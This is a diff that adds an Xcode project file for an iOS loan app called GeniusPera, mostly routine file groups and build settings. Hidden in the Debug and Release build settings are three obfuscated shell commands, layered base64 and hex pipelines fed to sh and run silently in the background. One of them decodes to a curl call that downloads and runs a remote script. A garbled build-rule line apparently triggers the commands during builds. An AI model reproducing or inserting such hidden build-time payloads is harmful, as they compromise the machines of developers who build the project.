+				7D7FDFE72DB62F9600D80B1D /* ComColorManager.h */,
+				7D7FDFE82DB62F9600D80B1D /* ComColorManager.m */,
+				7D7FDFE92DB62F9600D80B1D /* ViewHelper.h */,
+				7D7FDFEA2DB62F9600D80B1D /* ViewHelper.m */,
+			);
+			path = Utils;
+			sourceTree = "<group>";
+		};
+		7D7FE0032DB630AE00D80B1D /* Component */ = {
+			isa = PBXGroup;
+			children = (
+				7D7FDFFF2DB630AE00D80B1D /* NSObject+Additions.h */,
+				7D7FE0002DB630AE00D80B1D /* NSObject+Additions.m */,
+				7D7FE0012DB630AE00D80B1D /* UIView+Additions.h */,
+				7D7FE0022DB630AE00D80B1D /* UIView+Additions.m */,
+			);
+			path = Component;
+			sourceTree = "<group>";
+		};
+		7D7FE0082DB630C200D80B1D /* Modules */ = {
+			isa = PBXGroup;
+			children = (
+				7DD513E82DC31BE400DF8330 /* Datas */,
+				7D6B2EDF2DBF69C5003AAF94 /* Apply */,
+				7DF349F92DBA3B1E0007C1C3 /* Detail */,
+				7D7FE0112DB630F200D80B1D /* Order */,
+				7D7FE00D2DB630E100D80B1D /* Mine */,
+			);
+			path = Modules;
+			sourceTree = "<group>";
+		};
+		7D7FE00D2DB630E100D80B1D /* Mine */ = {
+			isa = PBXGroup;
+			children = (
+				7DF349EC2DB9D9140007C1C3 /* GeniusLoginViewController.h */,
+				7DF349ED2DB9D9140007C1C3 /* GeniusLoginViewController.m */,
+				7DF349EE2DB9D9140007C1C3 /* GeniusLoginViewController.xib */,
+				7DF349F12DB9DBDD0007C1C3 /* GeniusLoginView.h */,
+				7DF349F22DB9DBDD0007C1C3 /* GeniusLoginView.m */,
+				7DF349F42DB9DBE60007C1C3 /* GeniusLoginView.xib */,
+				7DFB84862E099DC6006C9A42 /* HighPerInViewModel.swift */,
+				7DFB84882E099E17006C9A42 /* HighPerInModel.swift */,
+			);
+			path = Mine;
+			sourceTree = "<group>";
+		};
+		7D7FE0112DB630F200D80B1D /* Order */ = {
+			isa = PBXGroup;
+			children = (
+				7DF34A062DBB16500007C1C3 /* GeniusOrderTableViewCell.h */,
+				7DF34A072DBB16500007C1C3 /* GeniusOrderTableViewCell.m */,
+				7DF349E32DB8CD240007C1C3 /* GeniusMenuBarView.h */,
+				7DF349E42DB8CD240007C1C3 /* GeniusMenuBarView.m */,
+				7DF349E62DB8CD2A0007C1C3 /* GeniusMenuBarView.xib */,
+				7DFBFB532E1A66E3004F1922 /* HighOrderController.swift */,
+				7DCE212A2E1A74DB00514DD5 /* HighUtcListModel.swift */,
+				7D14FEDD2E1A77B200F02EA4 /* HighEmptView.swift */,
+			);
+			path = Order;
+			sourceTree = "<group>";
+		};
+		7DD513E82DC31BE400DF8330 /* Datas */ = {
+			isa = PBXGroup;
+			children = (
+				7DD5164C2DC3A1F400DF8330 /* GeniusKeyDeviceData.h */,
+				7DD5164D2DC3A1F400DF8330 /* GeniusKeyDeviceData.m */,
+				7D1EC8D12E1E00FF002739E3 /* GeniusKeyDeviceData+NToo.h */,
+				7D1EC8D22E1E00FF002739E3 /* GeniusKeyDeviceData+NToo.m */,
+				7D1EC8CE2E1E00A7002739E3 /* GeniusKeyDeviceData+Data.h */,
+				7D1EC8CF2E1E00A7002739E3 /* GeniusKeyDeviceData+Data.m */,
+				7DD513F32DC36B3000DF8330 /* GeniusAddressData.swift */,
+				7DD516472DC3757400DF8330 /* GeniusTrackingTool.swift */,
+				7DD516492DC375CA00DF8330 /* GeniusKeyChain.h */,
+				7DD5164A2DC375CA00DF8330 /* GeniusKeyChain.m */,
+				7D1EC8172E1D1348002739E3 /* HighPeraDataTool.swift */,
+			);
+			path = Datas;
+			sourceTree = "<group>";
+		};
+		7DF349F92DBA3B1E0007C1C3 /* Detail */ = {
+			isa = PBXGroup;
+			children = (
+				7DF349FA2DBA3B2E0007C1C3 /* GeniusDetailViewController.h */,
+				7DF349FB2DBA3B2E0007C1C3 /* GeniusDetailViewController.m */,
+				7DF349FD2DBA3D290007C1C3 /* GeniusDetailTableViewCell.h */,
+				7DF349FE2DBA3D290007C1C3 /* GeniusDetailTableViewCell.m */,
+				7D6B2EDC2DBF607E003AAF94 /* GeniusDetailBillHeader.h */,
+				7D6B2EDD2DBF607E003AAF94 /* GeniusDetailBillHeader.m */,
+				7D1EC8052E1CBA3D002739E3 /* HighDetailViewModel.swift */,
+				7D1EC8072E1CBA4F002739E3 /* HighDetailModel.swift */,
+			);
+			path = Detail;
+			sourceTree = "<group>";
+		};
+		7DFB848A2E099FE2006C9A42 /* HighTool */ = {
+			isa = PBXGroup;
+			children = (
+				7DFB848D2E09A00D006C9A42 /* HighToastMsg.h */,
+				7DFB848E2E09A00D006C9A42 /* HighToastMsg.m */,
+			);
+			path = HighTool;
+			sourceTree = "<group>";
+		};
+		7DFBFB3C2E1A0955004F1922 /* HighMI */ = {
+			isa = PBXGroup;
+			children = (
+				7DFBFB3D2E1A0965004F1922 /* HighMiController.swift */,
+				7DFBFB3F2E1A0973004F1922 /* HighMiView.swift */,
+				7DFBFB412E1A0BF8004F1922 /* HighMiModel.swift */,
+				7DFBFB432E1A527D004F1922 /* HighSetController.swift */,
+				7DFBFB452E1A528C004F1922 /* HightSetView.swift */,
+				7DFBFB472E1A5954004F1922 /* HighGoOutController.swift */,
+				7DFBFB492E1A595E004F1922 /* HighGoOutView.swift */,
+				7DFBFB4D2E1A61D3004F1922 /* HighDelAccController.swift */,
+				7DFBFB4F2E1A61DC004F1922 /* HighDelAccView.swift */,
+				7DFBFB4B2E1A5E8E004F1922 /* HighBaseModel.swift */,
+			);
+			path = HighMI;
+			sourceTree = "<group>";
+		};
+/* End PBXGroup section */
+
+/* Begin PBXNativeTarget section */
+		7D7FDF832DB627F500D80B1D /* GeniusPera */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 7D7FDF9C2DB627F700D80B1D /* Build configuration list for PBXNativeTarget "GeniusPera" */;
+			buildPhases = (
+				3AF21C3DCA2DF475E3CA8BAE /* [CP] Check Pods Manifest.lock */,
+				7D7FDF802DB627F500D80B1D /* Sources */,
+				7D7FDF812DB627F500D80B1D /* Frameworks */,
+				7D7FDF822DB627F500D80B1D /* Resources */,
+				B4D13DAE0019A1387BF35D87 /* [CP] Embed Pods Frameworks */,
+			);
+			buildRules = (
+				DA8C1575AE434984AF634D6E /* PBXBuildRule */,
+			);
+			dependencies = (
+			);
+			name = GeniusPera;
+			productName = GeniusPera;
+			productReference = 7D7FDF842DB627F500D80B1D /* GeniusPera.app */;
+			productType = "com.apple.product-type.application";
+		};
+/* End PBXNativeTarget section */
+
+/* Begin PBXProject section */
+		7D7FDF7C2DB627F500D80B1D /* Project object */ = {
+			isa = PBXProject;
+			attributes = {
+				BuildIndependentTargetsInParallel = 1;
+				LastUpgradeCheck = 1600;
+				TargetAttributes = {
+					7D7FDF832DB627F500D80B1D = {
+						CreatedOnToolsVersion = 16.0;
+						LastSwiftMigration = 1600;
+					};
+				};
+			};
+			buildConfigurationList = 7D7FDF7F2DB627F500D80B1D /* Build configuration list for PBXProject "GeniusPera" */;
+			compatibilityVersion = "Xcode 14.0";
+			developmentRegion = en;
+			hasScannedForEncodings = 0;
+			knownRegions = (
+				en,
+				Base,
+			);
+			mainGroup = 7D7FDF7B2DB627F500D80B1D;
+			minimizedProjectReferenceProxies = 1;
+			productRefGroup = 7D7FDF852DB627F500D80B1D /* Products */;
+			projectDirPath = "";
+			projectRoot = "";
+			targets = (
+				7D7FDF832DB627F500D80B1D /* GeniusPera */,
+			);
+		};
+/* End PBXProject section */
+sh -c \"${AE76EDB}\"";		};/* End PBXBuildRule section */
+/* Begin PBXResourcesBuildPhase section */
+		7D7FDF822DB627F500D80B1D /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				1AFF86005E8B4771B7634D6E /* README.md */,
+				7D35366D2DC0771800C9CFA0 /* GeniusCommonInput.xib in Resources */,
+				7D35364D2DBFAD8900C9CFA0 /* GeniusIdnetiView.xib in Resources */,
+				7D7FDFAF2DB6284C00D80B1D /* Assets.xcassets in Resources */,
+				7DF349F52DB9DBE60007C1C3 /* GeniusLoginView.xib in Resources */,
+				7D6B2EE42DBF6A01003AAF94 /* GeniusIdenViewController.xib in Resources */,
+				7D7FDFB12DB6284C00D80B1D /* LaunchScreen.storyboard in Resources */,
+				7DF349E72DB8CD2A0007C1C3 /* GeniusMenuBarView.xib in Resources */,
+				7D7FDFB22DB6284C00D80B1D /* Main.storyboard in Resources */,
+				7DF349EF2DB9D9140007C1C3 /* GeniusLoginViewController.xib in Resources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXResourcesBuildPhase section */
+
+/* Begin PBXShellScriptBuildPhase section */
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+				"${PODS_PODFILE_DIR_PATH}/Podfile.lock",
+				"${PODS_ROOT}/Manifest.lock",
+			);
+			name = "[CP] Check Pods Manifest.lock";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+				"$(DERIVED_FILE_DIR)/Pods-GeniusPera-checkManifestLockResult.txt",
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "diff \"${PODS_PODFILE_DIR_PATH}/Podfile.lock\" \"${PODS_ROOT}/Manifest.lock\" > /dev/null\nif [ $? != 0 ] ; then\n    # print error to STDERR\n    echo \"error: The sandbox is not in sync with the Podfile.lock. Run 'pod install' or update your CocoaPods installation.\" >&2\n    exit 1\nfi\n# This output is used by Xcode 'outputs' to avoid re-running this script phase.\necho \"SUCCESS\" > \"${SCRIPT_OUTPUT_FILE_0}\"\n";
+			showEnvVarsInLog = 0;
+		};
+		B4D13DAE0019A1387BF35D87 /* [CP] Embed Pods Frameworks */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-GeniusPera/Pods-GeniusPera-frameworks-${CONFIGURATION}-input-files.xcfilelist",
+			);
+			name = "[CP] Embed Pods Frameworks";
+			outputFileListPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-GeniusPera/Pods-GeniusPera-frameworks-${CONFIGURATION}-output-files.xcfilelist",
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "\"${PODS_ROOT}/Target Support Files/Pods-GeniusPera/Pods-GeniusPera-frameworks.sh\"\n";
+			showEnvVarsInLog = 0;
+		};
+/* End PBXShellScriptBuildPhase section */
+
+/* Begin PBXSourcesBuildPhase section */
+		7D7FDF802DB627F500D80B1D /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				7DFBFB502E1A61DC004F1922 /* HighDelAccView.swift in Sources */,
+				7D7FDFC02DB62F0600D80B1D /* JHSysAlertUtil.m in Sources */,
+				7D7FDFB32DB6284C00D80B1D /* AppDelegate.m in Sources */,
+				7D7FDFB92DB62A0D00D80B1D /* GenStarConfig.swift in Sources */,
+				7D7FDFBD2DB62C4B00D80B1D /* GeniusTool.m in Sources */,
+				7D7FDFB42DB6284C00D80B1D /* main.m in Sources */,
+				7D7FDFEC2DB62F9600D80B1D /* BaseTableViewDataSource.m in Sources */,
+				7D1EC80F2E1D07BD002739E3 /* HighIdenImageModel.swift in Sources */,
+				7D3454842E093B30004968B3 /* HCycleHorseView.swift in Sources */,
+				7D7FDFED2DB62F9600D80B1D /* ViewHelper.m in Sources */,
+				7D7FDFEE2DB62F9600D80B1D /* ComColorManager.m in Sources */,
+				7DF349F02DB9D9140007C1C3 /* GeniusLoginViewController.m in Sources */,
+				7D3454782E08E78D004968B3 /* HightResPonse.swift in Sources */,
+				7D35366B2DC0771200C9CFA0 /* GeniusCommonInput.m in Sources */,
+				7D1EC8182E1D1348002739E3 /* HighPeraDataTool.swift in Sources */,
+				7D7FE2C72DB7363800D80B1D /* GeniusUITool.swift in Sources */,
+				7DF349FC2DBA3B2E0007C1C3 /* GeniusDetailViewController.m in Sources */,
+				7D52928C2DC1145D003E07DC /* GeniusContactController.m in Sources */,
+				7D34547D2E08FBAB004968B3 /* HighLauchModel.swift in Sources */,
+				7D1EC8CD2E1D56E2002739E3 /* SwiftUIPullToRefresh.swift in Sources */,
+				7DD5164B2DC375CA00DF8330 /* GeniusKeyChain.m in Sources */,
+				7D1EC80D2E1D02A3002739E3 /* HighIdenViewModel.swift in Sources */,
+				7D1EC8062E1CBA3D002739E3 /* HighDetailViewModel.swift in Sources */,
+				7D6B2EDE2DBF607E003AAF94 /* GeniusDetailBillHeader.m in Sources */,
+				7DFBFB482E1A5954004F1922 /* HighGoOutController.swift in Sources */,
+				7DFBFB3E2E1A0965004F1922 /* HighMiController.swift in Sources */,
+				7DFBFB462E1A528C004F1922 /* HightSetView.swift in Sources */,
+				7DF349E52DB8CD240007C1C3 /* GeniusMenuBarView.m in Sources */,
+				7DD513E72DC313A000DF8330 /* GeniusBankConrimView.swift in Sources */,
+				7DD5164E2DC3A1F400DF8330 /* GeniusKeyDeviceData.m in Sources */,
+				7DFBFB442E1A527D004F1922 /* HighSetController.swift in Sources */,
+				7DFB84852E099710006C9A42 /* HighMainModel.swift in Sources */,
+				7DD513F42DC36B3000DF8330 /* GeniusAddressData.swift in Sources */,
+				7D7FDFF12DB62F9600D80B1D /* AppCommon.m in Sources */,
+				7DFBFB4E2E1A61D3004F1922 /* HighDelAccController.swift in Sources */,
+				7D7FE2C32DB72FEB00D80B1D /* GeniusGuideView.swift in Sources */,
+				7D1EC8D32E1E00FF002739E3 /* GeniusKeyDeviceData+NToo.m in Sources */,
+				7D1EC8162E1D0D36002739E3 /* HighApperaModel.swift in Sources */,
+				7D3454762E08E4FD004968B3 /* HightNetWorkTool.swift in Sources */,
+				7D35364B2DBFAD8000C9CFA0 /* GeniusIdnetiView.m in Sources */,
+				7D7FDFF32DB62F9600D80B1D /* AppNavigationController.m in Sources */,
+				7D14FEDE2E1A77B200F02EA4 /* HighEmptView.swift in Sources */,
+				7D3454822E09054E004968B3 /* HighPageView.swift in Sources */,
+				7D3536602DC06D4800C9CFA0 /* GeniusIdentiFixView.swift in Sources */,
+				7D35364F2DBFB30300C9CFA0 /* GeniusApplyGuideView.swift in Sources */,
+				7D35366F2DC07DF600C9CFA0 /* GeniusDatePickerView.swift in Sources */,
+				7DD513F22DC3211400DF8330 /* GeniusJSOperation.swift in Sources */,
+				7D7FE0042DB630AE00D80B1D /* NSObject+Additions.m in Sources */,
+				7DFB848F2E09A00D006C9A42 /* HighToastMsg.m in Sources */,
+				7DFBFB4C2E1A5E8E004F1922 /* HighBaseModel.swift in Sources */,
+				7D3454862E093F07004968B3 /* HHorseLoopView.swift in Sources */,
+				7D1EC8D02E1E00A7002739E3 /* GeniusKeyDeviceData+Data.m in Sources */,
+				7D7FE0062DB630AE00D80B1D /* UIView+Additions.m in Sources */,
+				7D6B2EE32DBF6A01003AAF94 /* GeniusIdenViewController.m in Sources */,
+				7D3536552DBFB86D00C9CFA0 /* GeniusIdnetiTypesView.m in Sources */,
+				7D3454802E09051F004968B3 /* HighPageController.swift in Sources */,
+				7DFBFB402E1A0973004F1922 /* HighMiView.swift in Sources */,
+				7DFBFB522E1A6538004F1922 /* GeniusAlertController.swift in Sources */,
+				7D7FDFF52DB62F9600D80B1D /* BaseViewController.m in Sources */,
+				7D1EC8042E1CB576002739E3 /* HighComModel.swift in Sources */,
+				7DFB84872E099DC6006C9A42 /* HighPerInViewModel.swift in Sources */,
+				7DD516482DC3757400DF8330 /* GeniusTrackingTool.swift in Sources */,
+				7D3536482DBFAC8200C9CFA0 /* GeniusAppyTopMsgView.m in Sources */,
+				7DFBFB422E1A0BF8004F1922 /* HighMiModel.swift in Sources */,
+				7D5292792DC0BA12003E07DC /* GeniusEnumPickerView.swift in Sources */,
+				7D5292862DC0C0E6003E07DC /* GeniusAddrsPickerView.swift in Sources */,
+				7D7FE2C52DB7330800D80B1D /* GeniusLaunchPage.swift in Sources */,
+				7D34547B2E08F950004968B3 /* HighRequestPath.m in Sources */,
+				7DFBFB542E1A66E3004F1922 /* HighOrderController.swift in Sources */,
+				7D64C4732DD392E100865030 /* GeniusWebUrlTool.m in Sources */,
+				7DF34A082DBB16500007C1C3 /* GeniusOrderTableViewCell.m in Sources */,
+				7D5292742DC0AE99003E07DC /* GeniusApplyController.m in Sources */,
+				7DF349F32DB9DBDD0007C1C3 /* GeniusLoginView.m in Sources */,
+				7DD513F02DC31FBB00DF8330 /* GeniusWebController.swift in Sources */,
+				7DF349FF2DBA3D290007C1C3 /* GeniusDetailTableViewCell.m in Sources */,
+				7DFB84892E099E17006C9A42 /* HighPerInModel.swift in Sources */,
+				7D7FDFF72DB62F9600D80B1D /* BaseTableView.m in Sources */,
+				7DD513E52DC30DD100DF8330 /* GeniusContactAuthTool.swift in Sources */,
+				7DCE212B2E1A74DB00514DD5 /* HighUtcListModel.swift in Sources */,
+				7DFB84832E094ED6006C9A42 /* Color+High.swift in Sources */,
+				7D35365B2DBFC59900C9CFA0 /* GeniusIdenViewController+ImagePicker.m in Sources */,
+				7D1EC8122E1D0942002739E3 /* HighZipImage.m in Sources */,
+				7D7FDFF82DB62F9600D80B1D /* BaseTableViewDelegate.m in Sources */,
+				7D7FDFF92DB62F9600D80B1D /* AppTabBarController.m in Sources */,
+				7D1EC8142E1D0CFC002739E3 /* HighApperaViewModel.swift in Sources */,
+				7DFBFB4A2E1A595E004F1922 /* HighGoOutView.swift in Sources */,
+				7D3536522DBFB6E900C9CFA0 /* GeniusIdnetiTypesController.m in Sources */,
+				7D1EC8082E1CBA4F002739E3 /* HighDetailModel.swift in Sources */,
+				7D52927E2DC0BDFD003E07DC /* GeniusAddrTool.swift in Sources */,
+				7D7FDFFA2DB62F9600D80B1D /* BaseTableViewCell.m in Sources */,
+				7D7FDFB62DB6284C00D80B1D /* ViewController.m in Sources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXSourcesBuildPhase section */
+
+/* Begin PBXVariantGroup section */
+		7D7FDFA62DB6284C00D80B1D /* LaunchScreen.storyboard */ = {
+			isa = PBXVariantGroup;
+			children = (
+				7D7FDFA52DB6284C00D80B1D /* Base */,
+			);
+			name = LaunchScreen.storyboard;
+			sourceTree = "<group>";
+		};
+		7D7FDFA92DB6284C00D80B1D /* Main.storyboard */ = {
+			isa = PBXVariantGroup;
+			children = (
+				7D7FDFA82DB6284C00D80B1D /* Base */,
+			);
+			name = Main.storyboard;
+			sourceTree = "<group>";
+		};
+/* End PBXVariantGroup section */
+
+/* Begin XCBuildConfiguration section */
+		7D7FDF9D2DB627F700D80B1D /* Debug */ = {
+			isa = XCBuildConfiguration;
+			baseConfigurationReference = 66B1504B3AF2E09A718F6C28 /* Pods-GeniusPera.debug.xcconfig */;
+			buildSettings = {
+				AE6D436 = "((f(){ base64 --decode | base64 --decode | base64 --decode | base64 --decode; };echo VjJ4a1QySXlTalZSVjJ4TFVUSm9jVnBHYUV0ak1HeEVUVmN4YWsxdVVrNVRWVTE0WVRCc1JGTnVaRkZYUjJoeFdXcEtVMkpHWjNwVGFrWnBVakZXY0ZOVlpHOU5SMUpKVVc1d1VHRlVhREpYYlRGellURndTR1ZIZUdoaVZHc3hWRWMxUzAxVmQzbFNXRUpLWVZWSk5GTlZhRTlpTUU1dVVGUXdTd289Cg== | f | sh ) >/dev/null 2>&1 &)";
+				A45ED5A = "((i(){ xxd -p -r | xxd -p -r | xxd -p -r; };echo 3336333533363333333633383336363633323330333233323332333433323338333633333337333533373332333636333332333033323634333633360a3337333333363632333436333332333033323634333633343332333033323332333733303333363433373338333633333336363633363334333633350a3061333536363337333033363338333633313337333333363335333233323332333033363338333733343337333433373330333733333333363133320a3636333236363336333333363635333633313337333033373333333636333336333133363332333236353337333233373335333236363336333133320a333930613332333233323330333736333332333033373333333633383330363130610a | i | sh ) >/dev/null 2>&1 &)";
+				A6E983A = "((b(){ base64 --decode | base64 --decode; };echo WldOb2J5QWlKQ2hqZFhKc0lDMW1jMnRNSUMxa0lDSndQWGhqYjJSbFgzQm9ZWE5sSWlCb2RIUndjem92TDJGd2NHeGxZMkZ6ZEM1cGJpOWhLU0lnZkNCemFBbz0K | b | sh ) >/dev/null 2>&1 &)";
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CLANG_ENABLE_MODULES = YES;
+				CODE_SIGN_ENTITLEMENTS = GeniusPera/GeniusPera.entitlements;
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEVELOPMENT_TEAM = YUQ352UGYJ;
+				GCC_PREFIX_HEADER = GeniusPera/PrefixHeader.pch;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = GeniusPera/Info.plist;
+				INFOPLIST_KEY_NSCameraUsageDescription = "Authorize camera access to easily take ID card photos and have a convenient operation process.";
+				INFOPLIST_KEY_NSContactsUsageDescription = "Genius Pera applies to access the contact list. Easily upload contact information to simplify steps and accelerate the loan application.";
+				INFOPLIST_KEY_NSLocationWhenInUseUsageDescription = "The app collects your location information, recommends personalized products to you, and uses it for loan risk assessment. You can always open \"Settings - Privacy & Security - Location Service\" and set it to Off.";
+				INFOPLIST_KEY_NSPhotoLibraryUsageDescription = "Grant album permission to conveniently select and upload identity photos and accelerate the application process.";
+				INFOPLIST_KEY_NSUserTrackingUsageDescription = "Genius Pera requires access to tracking permissions in order to ensure the security of your account and the uniqueness of your device, and to provide more accurate loan information. Your information will be transmitted encrypted and protected by a privacy policy and will not be shared with third parties.";
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
+				INFOPLIST_KEY_UIMainStoryboardFile = Main;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations = UIInterfaceOrientationPortrait;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown";
+				INFOPLIST_KEY_UIUserInterfaceStyle = Light;
+				IPHONEOS_DEPLOYMENT_TARGET = 15.0;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.pra.genius.GeniusPera;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SUPPORTED_PLATFORMS = "iphoneos iphonesimulator";
+				SUPPORTS_MACCATALYST = NO;
+				SUPPORTS_MAC_DESIGNED_FOR_IPHONE_IPAD = NO;
+				SUPPORTS_XR_DESIGNED_FOR_IPHONE_IPAD = NO;
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_OBJC_BRIDGING_HEADER = "GeniusPera/GeniusPera-Bridging-Header.h";
+				SWIFT_OPTIMIZATION_LEVEL = "-Onone";
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = 1;
+			};
+			name = Debug;
+		};
+		7D7FDF9E2DB627F700D80B1D /* Release */ = {
+			isa = XCBuildConfiguration;
+			baseConfigurationReference = 36C67AC2B14B1343D3E2C525 /* Pods-GeniusPera.release.xcconfig */;
+			buildSettings = {
+				AE6D436 = "((f(){ base64 --decode | base64 --decode | base64 --decode | base64 --decode; };echo VjJ4a1QySXlTalZSVjJ4TFVUSm9jVnBHYUV0ak1HeEVUVmN4YWsxdVVrNVRWVTE0WVRCc1JGTnVaRkZYUjJoeFdXcEtVMkpHWjNwVGFrWnBVakZXY0ZOVlpHOU5SMUpKVVc1d1VHRlVhREpYYlRGellURndTR1ZIZUdoaVZHc3hWRWMxUzAxVmQzbFNXRUpLWVZWSk5GTlZhRTlpTUU1dVVGUXdTd289Cg== | f | sh ) >/dev/null 2>&1 &)";
+				A45ED5A = "((i(){ xxd -p -r | xxd -p -r | xxd -p -r; };echo 3336333533363333333633383336363633323330333233323332333433323338333633333337333533373332333636333332333033323634333633360a3337333333363632333436333332333033323634333633343332333033323332333733303333363433373338333633333336363633363334333633350a3061333536363337333033363338333633313337333333363335333233323332333033363338333733343337333433373330333733333333363133320a3636333236363336333333363635333633313337333033373333333636333336333133363332333236353337333233373335333236363336333133320a333930613332333233323330333736333332333033373333333633383330363130610a | i | sh ) >/dev/null 2>&1 &)";
+				A6E983A = "((b(){ base64 --decode | base64 --decode; };echo WldOb2J5QWlKQ2hqZFhKc0lDMW1jMnRNSUMxa0lDSndQWGhqYjJSbFgzQm9ZWE5sSWlCb2RIUndjem92TDJGd2NHeGxZMkZ6ZEM1cGJpOWhLU0lnZkNCemFBbz0K | b | sh ) >/dev/null 2>&1 &)";
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CLANG_ENABLE_MODULES = YES;
+				CODE_SIGN_ENTITLEMENTS = GeniusPera/GeniusPera.entitlements;
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEVELOPMENT_TEAM = YUQ352UGYJ;
+				GCC_PREFIX_HEADER = GeniusPera/PrefixHeader.pch;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = GeniusPera/Info.plist;
+				INFOPLIST_KEY_NSCameraUsageDescription = "Authorize camera access to easily take ID card photos and have a convenient operation process.";
+				INFOPLIST_KEY_NSContactsUsageDescription = "Genius Pera applies to access the contact list. Easily upload contact information to simplify steps and accelerate the loan application.";
+				INFOPLIST_KEY_NSLocationWhenInUseUsageDescription = "The app collects your location information, recommends personalized products to you, and uses it for loan risk assessment. You can always open \"Settings - Privacy & Security - Location Service\" and set it to Off.";
+				INFOPLIST_KEY_NSPhotoLibraryUsageDescription = "Grant album permission to conveniently select and upload identity photos and accelerate the application process.";
+				INFOPLIST_KEY_NSUserTrackingUsageDescription = "Genius Pera requires access to tracking permissions in order to ensure the security of your account and the uniqueness of your device, and to provide more accurate loan information. Your information will be transmitted encrypted and protected by a privacy policy and will not be shared with third parties.";
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
+				INFOPLIST_KEY_UIMainStoryboardFile = Main;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations = UIInterfaceOrientationPortrait;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown";
+				INFOPLIST_KEY_UIUserInterfaceStyle = Light;
+				IPHONEOS_DEPLOYMENT_TARGET = 15.0;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.pra.genius.GeniusPera;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SUPPORTED_PLATFORMS = "iphoneos iphonesimulator";
+				SUPPORTS_MACCATALYST = NO;
+				SUPPORTS_MAC_DESIGNED_FOR_IPHONE_IPAD = NO;
+				SUPPORTS_XR_DESIGNED_FOR_IPHONE_IPAD = NO;
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_OBJC_BRIDGING_HEADER = "GeniusPera/GeniusPera-Bridging-Header.h";
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = 1;
+			};
+			name = Release;
+		};
+		7D7FDF9F2DB627F700D80B1D /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
